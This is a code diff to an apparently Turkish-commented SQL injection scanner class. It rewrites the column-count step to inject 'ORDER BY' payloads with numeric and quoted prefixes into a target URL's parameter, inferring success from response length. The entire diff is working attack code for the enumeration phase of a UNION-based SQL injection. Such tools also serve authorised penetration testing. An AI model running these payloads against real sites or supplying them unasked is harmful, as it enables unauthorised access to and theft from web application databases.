@@ -317,21 +317,27 @@ class SQLiScanner:
     
     def _find_column_count(self, url, param_name):
         """ORDER BY ile sutun sayisini bul"""
-        for i in range(1, 21):
-            payload = f"1' ORDER BY {i}--"
-            test_url = self._inject_payload(url, param_name, payload)
-            
-            try:
-                response = self.session.get(test_url, timeout=self.timeout)
+        # Hem numeric hem string-based dene
+        for prefix in ["55", "55'", "1'"]:
+            for i in range(1, 21):
+                payload = f"{prefix} ORDER BY {i}--"
+                test_url = self._inject_payload(url, param_name, payload)
                 
-                # Eger hata yoksa bu sutun var
-                if response.status_code == 200 and 'error' not in response.text.lower():
-                    continue
-                else:
-                    # Hata verdi, onceki sutun sayisi dogru
-                    return i - 1
-            except:
-                return i - 1
+                try:
+                    response = self.session.get(test_url, timeout=self.timeout)
+                    
+                    # Eger hata yoksa bu sutun var
+                    if response.status_code == 200 and len(response.content) > 1000:
+                        continue
+                    else:
+                        # Hata verdi, onceki sutun sayisi dogru
+                        if i > 1:
+                            return i - 1
+                        break
+                except:
+                    if i > 1:
+                        return i - 1
+                    break
         
         return 0
     
